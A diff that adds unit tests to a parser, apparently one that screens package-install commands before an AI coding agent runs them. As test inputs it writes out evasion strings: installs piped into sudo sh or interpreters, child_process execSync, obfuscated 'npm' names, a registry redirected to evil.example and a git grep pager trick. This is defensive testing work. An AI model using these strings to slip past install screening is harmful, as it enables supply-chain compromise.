@@ -200,6 +200,54 @@ describe("parseInstallCommand fails closed", () => {
   });
 });
 
+describe("parseInstallCommand fails closed, round 2", () => {
+  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
+  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
+
+  it("treats -p before the subcommand as a boolean (npm --parseable)", () => {
+    expect(specs("npm -p i evil")).toEqual(["evil"]);
+    expect(concerns("npm --package=evil install foo")).toMatch(/package/);
+  });
+
+  it("asks on an unknown npm subcommand with arguments", () => {
+    expect(concerns("npm frobnicate evil")).toMatch(/subcommand/);
+  });
+
+  it.each(["echo npm i evil | sudo sh", "echo npm i evil | /bin/bash -s", "echo npm i evil | env python3", "echo npm i evil | perl"])(
+    "asks when text reaches a shell or interpreter through a pipe: %s",
+    (cmd) => expect(concerns(cmd)).toMatch(/shell|interpreter/),
+  );
+
+  it.each([
+    "npm run x -- npm i evil",
+    "npm explore lodash -- npm i evil",
+    "yarn node -e require('child_process').execSync('npm i evil')",
+    "npx some-tool npm i evil",
+  ])("asks when a script or tool is handed a package-manager command: %s", (cmd) => {
+    expect(concerns(cmd)).not.toBe("");
+  });
+
+  it("re-parses yarn workspaces foreach", () => {
+    expect(specs("yarn workspaces foreach -A add evil")).toContain("evil");
+  });
+
+  it.each(['n"p"m i evil', "n\\pm i evil", "np^m i evil"])("asks on an obfuscated package manager name: %s", (cmd) => {
+    expect(concerns(cmd) + specs(cmd).join(" ")).not.toBe("");
+  });
+
+  it("removes interior quotes from install arguments", () => {
+    expect(specs('npm i e"vi"l')).toEqual(["evil"]);
+  });
+
+  it("catches scoped registry config variables", () => {
+    expect(concerns("env npm_config_@acme:registry=https://evil.example npm i @acme/x")).toMatch(/registry/);
+  });
+
+  it("does not exempt git grep, which can open a pager command", () => {
+    expect(concerns("git grep -Onpm i evil")).not.toBe("");
+  });
+});
+
 describe("runClaudeHook", () => {
   const deps = { fetchJson: replayFetchJson("fixtures"), now: new Date("2026-12-28T12:00:00Z") };
   const input = (command: string, tool = "Bash") =>
